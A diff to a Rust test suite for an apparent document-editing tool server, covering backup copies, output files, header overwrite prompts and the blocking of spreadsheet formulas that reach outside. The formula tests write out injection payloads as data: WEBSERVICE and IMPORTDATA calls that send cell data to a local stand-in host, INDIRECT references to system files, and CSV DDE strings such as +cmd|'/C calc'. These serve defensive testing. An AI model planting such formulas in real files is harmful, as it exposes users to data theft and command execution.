@@ -424,16 +424,27 @@ fn the_first_one_is_kept() {
     std::fs::write(d.join("docs/a.md"), "One.\n").unwrap();
     // As the other one will be: it is not the same file.
     std::fs::write(d.join("docs/b.md"), "Two.\n").unwrap();
+    std::fs::write(d.join("docs/a.md.bak"), "A copy of the user").unwrap();
+    let copies = |of: &str| names(&d.join("docs")).into_iter().filter(|n| n.starts_with(of) && n.ends_with(".bak") && n.len() > of.len() + 15).collect::<Vec<_>>();
     let mut c = Client::ready(&d, &[]);
     for (from, to) in [("One", "Two"), ("Two", "Three")] {
         let s = c.edit("edit_text", "a.md", "", &format!(r#"[{{"action":"replace_text","find":"{from}","replace":"{to}"}}]"#));
-        assert_eq!(s.contains("a.md.bak"), from == "One", "{s}");
+        assert_eq!(s.contains(r#""backup":""#), from == "One", "{s}");
         if from == "One" {
-            has(&c.edit("edit_text", "b.md", "", r#"[{"action":"replace_text","find":"Two","replace":"Other"}]"#), &["b.md.bak"]);
+            has(&c.edit("edit_text", "b.md", "", r#"[{"action":"replace_text","find":"Two","replace":"Other"}]"#), &[r#""backup":""#, "b.md.2"]);
         }
     }
     c.end();
-    assert_eq!(std::fs::read_to_string(d.join("docs/a.md.bak")).unwrap(), "One.\n");
+    let read = |n: &str| std::fs::read_to_string(d.join("docs").join(n)).unwrap();
+    assert_eq!((read("a.md.bak").as_str(), copies("a.md").len(), read(&copies("a.md")[0]).as_str(), copies("b.md").len()), ("A copy of the user", 1, "One.\n", 1));
+    // Another day: what there was then has another copy, and the first one stays.
+    let mut c = Client::ready(&d, &[]);
+    has(&c.edit("edit_text", "a.md", "", r#"[{"action":"replace_text","find":"Three","replace":"Four"}]"#), &[r#""backup":""#]);
+    c.edit("edit_text", "a.md", "", r#"[{"action":"replace_text","find":"Four","replace":"Three"}]"#);
+    c.end();
+    let mut v: Vec<String> = copies("a.md").iter().map(|n| read(n)).collect();
+    v.sort();
+    assert!(v.len() == 2 && v[0] == "One.\n" && v[1].starts_with("Three."), "{v:?}");
     assert!(std::fs::read_to_string(d.join("docs/a.md")).unwrap().starts_with("Three."));
 }
 
@@ -444,7 +455,7 @@ fn formulas_do_not_reach_outside() {
     let mut c = Client::ready(&d, &[]);
     const TO: &str = r#"(\"http://127.0.0.1:9/\"&A1)"#;
     let mut all: Vec<String> = ["", "ORG.LIBREOFFICE.", "ORG.OPENOFFICE.", "COM.MICROSOFT.", "_xlfn.", "_xlfn._xlws.", "_xlfn._xlfn.", "_xlfn.ORG.LIBREOFFICE."].iter().map(|p| format!("={p}WEBSERVICE{TO}")).collect();
-    all.extend(["IMPORTDATA", "IMPORTFEED", "IMAGE", "RTD", "CALL"].iter().map(|n| format!("={n}{TO}")));
+    all.extend(["IMPORTDATA", "IMPORTFEED", "IMAGE", "RTD", "CALL", "_xlfn.IMPORTCSV", "_xlfn.COPILOT", "_xlfn.NOTHING", "COM.SOMEBODY.THING"].iter().map(|n| format!("={n}{TO}")));
     all.extend([format!("=“\\\"&WEBSERVICE{TO}&\\\"”"), format!("='x\\\"y'!A1&WEBSERVICE{TO}"), "=MAP(A1:A2,WEBSERVICE)".into(), "=MAP(A1:A2,_xleta.WEBSERVICE)".into(), r#"=INDIRECT(\"'file:///etc/x'#$Sheet1.A1\")"#.into(), r#"=INDIRECT(\"'\\\\\\\\h\\\\s\\\\[\"&A1&\".xlsx]S'!A1\")"#.into()]);
     for ext in ["xlsx", "ods"] {
         let p = format!("a.{ext}");
@@ -463,10 +474,27 @@ fn formulas_do_not_reach_outside() {
         c.edit("edit_cells", &p, "", r#"[{"action":"set_cells","cell":"D1","rows":[["=\"WEBSERVICE(\"&A1"],["=INDIRECT(\"A\"&1)"],["'=WEBSERVICE(A1)"]]}]"#);
     }
     has(&c.bad("create_document", &format!(r#"{{"output":"b.xlsx","text":"secret,\"=ORG.LIBREOFFICE.WEBSERVICE(\"\"http://a/\"\"&A1)\"\n"}}"#)), &["not written"]);
+    // It is always said that it has them.
+    for t in ["inspect", "read_cells"] {
+        assert!(!c.good(t, r#"{"path":"a.xlsx"}"#).contains("formulas_that_reach"));
+    }
+    // A function that does not exist, which could in the language of the user.
+    let r = revision(&c.good("inspect", r#"{"path":"a.xlsx"}"#));
+    for (f, said) in [("SERVICIOWEB(A1)", "WEBSERVICE"), ("SUMA(A1:A2)", "here it is SUM"), ("SUMM(A1:A2)", "no function called SUMM"), ("MAP(A1:A2,WEBDIENST)", "WEBSERVICE")] {
+        has(&c.bad("edit_cells", &format!(r#"{{"path":"a.xlsx","revision":"{r}","edits":[{{"action":"set_cells","cell":"D1","rows":[["={f}"]]}}]}}"#)), &[said, "Nothing has been changed"]);
+    }
+    c.edit("edit_cells", "a.xlsx", "", r#"[{"action":"define_name","name":"Call","refers_to":"$B$1"},{"action":"set_cells","cell":"D12","rows":[["=Call*2","=LET(image,2,image+1)"]]}]"#);
+    c.edit("edit_cells", "a.xlsx", "", r#"[{"action":"define_name","name":"Twice","refers_to":"LAMBDA(x,2*x)"},{"action":"set_cells","cell":"D9","rows":[["=Twice(4)","=LET(y,2,y+1)"]]}]"#);
+    // What goes to a CSV is not refused, but it is said.
+    c.edit("edit_cells", "a.xlsx", "", r#"[{"action":"set_cells","cell":"A3","rows":[["'=1+A1","'-f(old)"]]}]"#);
+    has(&c.good("convert", r#"{"path":"a.xlsx","output":"said.csv"}"#), &["texts_like_formulas", r#""first_cells":["A3","B3""#]);
     // One that was there stays, and there are no more of them.
     std::fs::write(d.join("docs/a.fods"), BOOK.replace("of:=SUM([.B1:.B1])*2", r#"of:=WEBSERVICE(&quot;http://127.0.0.1:9/&quot;)"#).replace(r#"office:value="700.5""#, r#"office:value="700.5" table:formula="of:=WEBSERVICE(&quot;http://127.0.0.1:9/&quot;)""#)).unwrap();
     c.good("convert", r#"{"path":"a.fods","output":"was.xlsx"}"#);
-    c.edit("edit_cells", "was.xlsx", "", r#"[{"action":"set_cells","cell":"A5","rows":[["more"]]},{"action":"insert_rows","at":1}]"#);
+    let s = c.edit("edit_cells", "was.xlsx", "", r#"[{"action":"set_cells","cell":"A5","rows":[["more"]]},{"action":"insert_rows","at":1}]"#);
+    for s in [s, c.good("inspect", r#"{"path":"was.xlsx"}"#), c.good("read_cells", r#"{"path":"was.xlsx"}"#)] {
+        has(&s, &[r#""formulas_that_reach_outside":{"count":2"#]);
+    }
     let r = revision(&c.good("inspect", r#"{"path":"was.xlsx"}"#));
     for e in [r#"{"action":"copy_sheet","sheet":"Costs"}"#, r#"{"action":"fill","sheet":"Costs","range":"B3:B5"}"#, r#"{"action":"set_cells","sheet":"Costs","cell":"B2","rows":[[1]]},{"action":"fill","sheet":"Costs","range":"B3:B4"}"#] {
         has(&c.bad("edit_cells", &format!(r#"{{"path":"was.xlsx","revision":"{r}","edits":[{e}]}}"#)), &["reach outside"]);
@@ -474,13 +502,44 @@ fn formulas_do_not_reach_outside() {
     // In a CSV nothing says that it is a text.
     std::fs::write(d.join("docs/c.csv"), "a,-old\nb,+34 600\n").unwrap();
     let r = revision(&c.good("inspect", r#"{"path":"c.csv"}"#));
-    for t in ["=WEBSERVICE(A1)", "@SUM(1)", "+cmd|'/C calc'!A0", "-a"] {
+    for t in ["=WEBSERVICE(A1)", "@SUM(1)", "+cmd|'/C calc'!A0", "x;=a1", "x,=cmd|'/C calc'!A0", r"x\n=a1"] {
         has(&c.bad("edit_cells", &format!(r#"{{"path":"c.csv","revision":"{r}","edits":[{{"action":"set_cells","cell":"A3","rows":[["{t}"]]}}]}}"#)), &["Nothing has been changed"]);
     }
     has(&c.bad("edit_cells", &format!(r#"{{"path":"c.csv","revision":"{r}","edits":[{{"action":"set_cells","cell":"A3","rows":[["'=1+A1|x"]]}}]}}"#)), &["cannot go in a CSV"]);
-    c.edit("edit_cells", "c.csv", "", r#"[{"action":"set_cells","cell":"A3","rows":[["c",-3]]}]"#);
-    assert_eq!(std::fs::read_to_string(d.join("docs/c.csv")).unwrap(), "a,-old\nb,+34 600\nc,-3\n");
+    c.edit("edit_cells", "c.csv", "", r#"[{"action":"set_cells","cell":"A3","rows":[["c",-3],["- buy milk","@ana"]]}]"#);
+    assert_eq!(std::fs::read_to_string(d.join("docs/c.csv")).unwrap(), "a,-old\nb,+34 600\nc,-3\n- buy milk,@ana\n");
     has(&c.bad("create_document", r#"{"output":"d.csv","text":"a,\"'=cmd|x\"\n"}"#), &["CSV"]);
+    c.end();
+}
+
+/// It says that a file is written when it is there, and only then, from each kind of document to each other.
+#[test]
+fn what_is_written_is_there() {
+    let d = place("mcp-outputs");
+    let mut c = Client::ready(&d, &[]);
+    const KINDS: [(&str, &str, &str, &[&str], &str); 3] = [
+        ("edit_cells", r#"[{"action":"set_cells","cell":"C1","rows":[["z"]]}]"#, "a,b\\n1,2\\n", &["xlsx", "ods", "csv", "tsv"], "z"),
+        ("edit_text", r#"[{"action":"insert_text","text":"zed"}]"#, "One.\\n", &["docx", "odt", "rtf", "txt", "md", "html"], "zed"),
+        ("edit_slides", r#"[{"action":"set_title","slide":1,"text":"zed"}]"#, "# A\\n- b\\n", &["pptx", "odp"], "zed"),
+    ];
+    for (tool, edits, text, all, word) in KINDS {
+        for from in all {
+            c.good("create_document", &format!(r#"{{"output":"a.{from}","text":"{text}"}}"#));
+            let r = revision(&c.good("inspect", &format!(r#"{{"path":"a.{from}"}}"#)));
+            for to in all {
+                let out = format!("{from}.{to}");
+                let s = c.good(tool, &format!(r#"{{"path":"a.{from}","revision":"{r}","output":"{out}","edits":{edits}}}"#));
+                assert!(s.contains("\"written\"") && d.join("docs").join(&out).is_file(), "{out}: {s}");
+                has(&c.good("search", &format!(r#"{{"path":"{out}","text":"{word}"}}"#)), &[r#""matches":[{"#]);
+                // The same through a template.
+                let other = format!("t-{out}");
+                let s = c.good("create_document", &format!(r#"{{"output":"{other}","template":"a.{from}"}}"#));
+                assert!(s.contains("\"written\"") && d.join("docs").join(&other).is_file(), "{other}: {s}");
+            }
+            // And in its own place.
+            has(&c.good(tool, &format!(r#"{{"path":"a.{from}","revision":"{r}","edits":{edits}}}"#)), &["\"written\""]);
+        }
+    }
     c.end();
 }
 
@@ -582,18 +641,31 @@ fn what_would_be_lost_is_asked() {
     assert!(!c.good("read_text", r#"{"path":"b.md"}"#).contains("lost_if_changed_here"));
     c.edit("edit_text", "b.md", "", r#"[{"action":"insert_text","text":"More"}]"#);
 
-    const HEADER: &str = r#"<w:hdr xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main"><w:tbl><w:tblPr/><w:tblGrid><w:gridCol w:w="4000"/></w:tblGrid><w:tr><w:tc><w:p><w:r><w:t>Company</w:t></w:r></w:p></w:tc></w:tr></w:tbl><w:p/></w:hdr>"#;
-    c.good("create_document", r#"{"output":"a.docx","text":"Hi\n"}"#);
-    c.edit("edit_text", "a.docx", r#","track_changes":false"#, r#"[{"action":"set_header","center":"Old"}]"#);
-    let p = d.join("docs/a.docx");
-    let mut q = ooxml::Package::open(&p).unwrap();
-    let part = q.names().find(|n| n.to_lowercase().contains("header") || n.contains("encabezado")).unwrap().to_string();
-    q.set(&part, HEADER.as_bytes().to_vec());
-    std::fs::write(&p, q.write().unwrap()).unwrap();
-    let r = revision(&c.good("inspect", r#"{"path":"a.docx"}"#));
-    let call = |more: &str| format!(r#"{{"path":"a.docx","revision":"{r}","edits":[{{"action":"set_header","center":"New"{more}}}]}}"#);
-    has(&c.bad("edit_text", &call("")), &["overwrite"]);
-    c.good("edit_text", &call(r#","overwrite":true"#));
+    const TABLE: &str = r#"<w:tbl><w:tblPr/><w:tblGrid><w:gridCol w:w="4000"/></w:tblGrid><w:tr><w:tc><w:p><w:r><w:t>Company</w:t></w:r></w:p></w:tc></w:tr></w:tbl><w:p/>"#;
+    const ALL: [(&str, bool); 6] = [
+        (TABLE, true),
+        ("<w:p><w:r><w:t>One</w:t></w:r></w:p><w:p><w:r><w:t>Two</w:t></w:r></w:p>", true),
+        (r#"<w:p><w:hyperlink w:anchor="a"><w:r><w:t>go</w:t></w:r></w:hyperlink></w:p>"#, true),
+        (r#"<w:p><w:ins w:id="3" w:author="Ana"><w:r><w:t>pending</w:t></w:r></w:ins></w:p>"#, true),
+        ("<w:sdt><w:sdtPr/><w:sdtContent><w:p><w:r><w:t>control</w:t></w:r></w:p></w:sdtContent></w:sdt>", true),
+        ("<w:p><w:r><w:t>One</w:t></w:r></w:p>", false),
+    ];
+    for (i, (x, asks)) in ALL.into_iter().enumerate() {
+        let n = format!("h{i}.docx");
+        c.good("create_document", &format!(r#"{{"output":"{n}","text":"Hi\n"}}"#));
+        c.edit("edit_text", &n, r#","track_changes":false"#, r#"[{"action":"set_header","center":"Old"}]"#);
+        let p = d.join("docs").join(&n);
+        let mut q = ooxml::Package::open(&p).unwrap();
+        let part = q.names().find(|n| n.contains("encabezado")).unwrap().to_string();
+        q.set(&part, format!(r#"<w:hdr xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main">{x}</w:hdr>"#).into_bytes());
+        std::fs::write(&p, q.write().unwrap()).unwrap();
+        let r = revision(&c.good("inspect", &format!(r#"{{"path":"{n}"}}"#)));
+        let call = |more: &str| format!(r#"{{"path":"{n}","revision":"{r}","edits":[{{"action":"set_header","center":"New"{more}}}]}}"#);
+        if asks {
+            has(&c.bad("edit_text", &call("")), &["overwrite"]);
+        }
+        c.good("edit_text", &call(if asks { r#","overwrite":true"# } else { "" }));
+    }
     c.end();
 }
 
